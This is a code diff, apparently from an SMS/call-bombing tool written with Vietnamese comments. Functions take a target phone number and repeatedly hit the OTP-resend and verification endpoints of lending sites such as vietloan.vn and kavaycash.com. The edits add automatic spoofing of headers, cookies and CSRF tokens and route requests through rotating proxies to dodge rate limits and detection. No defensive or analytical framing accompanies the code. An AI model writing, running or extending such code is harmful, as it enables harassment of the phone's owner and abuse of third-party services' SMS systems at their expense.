@@ -59,13 +59,14 @@ def call2(phone):
             '_token': header_generator.generate_csrf_token(),
         }
 
-        # Sử dụng auto-detection - hệ thống sẽ tự động tạo headers/cookies phù hợp
+        # Sử dụng auto-detection - hệ thống sẽ tự động tạo headers/cookies phù hợp cho vietloan.vn
         response = post_with_proxy(
             'https://vietloan.vn/register/phone-resend',
             data=data,
             verify=False,
             timeout=15,
-            auto_headers=True  # Kích hoạt auto-detection
+            auto_headers=True,  # Tự động tạo headers phù hợp với vietloan.vn
+            use_proxy=True      # Tự động sử dụng proxy từ ProxyManager
         )
         return response
     except Exception as e:
@@ -80,29 +81,23 @@ def call2(phone):
 
 def call3(phone):
     try:
-        # Sử dụng SuperRandomHeaders để tạo headers và cookies realistic
-        cookies = header_generator.generate_realistic_cookies()
-        headers = header_generator.generate_realistic_headers()
-        
-        # Cập nhật headers cho vietloan.vn
-        headers.update({
-            'origin': 'https://vietloan.vn',
-            'referer': 'https://vietloan.vn/register'
-        })
-
         data = {
             'phone': phone,
             '_token': header_generator.generate_csrf_token(),
         }
 
-        # Sử dụng post_with_proxy với timeout và retry
+        # Sử dụng auto-detection - hệ thống tự động:
+        # 1. Nhận biết domain vietloan.vn từ URL
+        # 2. Tạo headers phù hợp (authority, origin, referer, content-type)
+        # 3. Tạo cookies phù hợp (XSRF-TOKEN, sessionid, utm_uid)
+        # 4. Chọn proxy phù hợp và retry khi cần
         response = post_with_proxy(
             'https://vietloan.vn/register/phone-resend',
-            cookies=cookies,
-            headers=headers,
             data=data,
             verify=False,
-            timeout=15
+            timeout=15,
+            auto_headers=True,  # Kích hoạt auto-detection
+            use_proxy=True      # Tự động quản lý proxy
         )
         return response
     except Exception as e:
@@ -259,25 +254,30 @@ def call7(phone):
 
 def sms0(phone):
     try:
-        # Override một số cookies cần thiết
+        # Cách 1: Để hệ thống tự động xử lý hoàn toàn
+        response = get_with_proxy(
+            'https://kavaycash.com/verification/', 
+            timeout=15,
+            auto_headers=True  # Tự động tạo mọi thứ
+        )
+        
+        # Cách 2: Override một số cookies/headers cụ thể nếu cần
         custom_cookies = {
-            'csrftoken': header_generator.generate_csrf_token(),
-            'tel': phone,
+            'tel': phone,  # Thêm cookie đặc biệt
         }
         
         custom_headers = {
-            'Host': 'kavaycash.com',
-            'Referer': 'https://kavaycash.com/',
-            'X-Requested-With': 'mark.via.gp',
+            'X-Requested-With': 'mark.via.gp',  # Thêm header đặc biệt
         }
 
-        # Sử dụng auto-detection với custom override
+        # Hệ thống sẽ merge với auto-generated headers/cookies
         response = get_with_proxy(
             'https://kavaycash.com/verification/', 
-            cookies=custom_cookies,
-            headers=custom_headers,
+            cookies=custom_cookies,  # Sẽ được merge với auto cookies
+            headers=custom_headers,  # Sẽ được merge với auto headers
             timeout=15,
-            auto_headers=True
+            auto_headers=True,
+            use_proxy=True
         )
         return response
     except Exception as e:
